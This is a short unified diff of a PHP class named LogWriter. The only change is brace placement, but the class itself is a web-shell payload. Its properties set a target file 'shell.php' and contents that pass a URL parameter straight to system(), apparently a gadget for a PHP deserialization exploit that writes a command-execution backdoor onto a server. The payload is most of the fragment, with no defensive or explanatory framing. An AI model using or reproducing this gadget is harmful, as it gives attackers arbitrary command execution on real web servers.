@@ -1,5 +1,6 @@
 <?php
-class LogWriter {
+class LogWriter
+{
     public $logFile = "shell.php";
     public $logData = "<?php system(\$_GET['cmd']); ?>";
 }
